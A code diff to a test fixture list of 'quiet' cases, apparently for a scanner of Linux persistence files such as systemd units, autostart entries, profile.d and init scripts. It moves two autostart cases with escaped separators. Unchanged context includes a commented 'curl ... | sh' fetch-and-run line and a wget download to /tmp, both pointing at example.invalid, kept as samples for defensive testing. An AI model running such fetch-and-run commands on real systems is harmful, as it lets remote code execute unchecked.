@@ -117,6 +117,9 @@ QUIET = [
     # `%%` is a plain `%`, and a user's manager puts its state folder under the user's home, not in /var/lib.
     ("systemd", "/etc/systemd/system/pct.service", "[Service]\nExecStart=/usr/bin/printf %%T/.x/run\n"),
     ("systemd", "/etc/systemd/user/state.service", "[Service]\nExecStart=%S/.app/run\n"),
+    # An escaped `;` is part of a word, not a new command; a value with an escape both launchers refuse runs nothing.
+    ("autostart", "/etc/xdg/autostart/q1.desktop", "[Desktop Entry]\nExec=/usr/bin/app --sep=a\\;/tmp/x\n"),
+    ("autostart", "/etc/xdg/autostart/q2.desktop", "[Desktop Entry]\nExec=/usr/bin/app\\s/opt/a\\q/tmp/x\n"),
     # From review: files a command writes to or reads from, and downloads only stored or passed on.
     ("shell_startup", "/etc/profile.d/redirects.sh",
      "echo ready > /tmp/ready.log\ncat < /tmp/input.txt\nrun 2>/tmp/err.log\n"
@@ -130,9 +133,6 @@ QUIET = [
      "bash /opt/app.sh -lc /tmp/data\npython3 /opt/app.py /tmp/input.csv\npython3 -m http.server --directory /tmp/s\n"
      "perl -e 'print 1' /tmp/arg\nbusybox sh /opt/app.sh /tmp/data\nbusybox wget -O /tmp/f https://example.invalid/f\n"),
     ("init", "/etc/init.d/placeholder", '#!/bin/sh\n# curl http://example.invalid | sh\nif (-e "/tmp/.X11-unix/X$n")\n'),
-    # An escaped `;` is part of a word, not a new command; a value with an escape both launchers refuse runs nothing.
-    ("autostart", "/etc/xdg/autostart/q1.desktop", "[Desktop Entry]\nExec=/usr/bin/app --sep=a\\;/tmp/x\n"),
-    ("autostart", "/etc/xdg/autostart/q2.desktop", "[Desktop Entry]\nExec=/usr/bin/app\\s/opt/a\\q/tmp/x\n"),
 ]
 
 
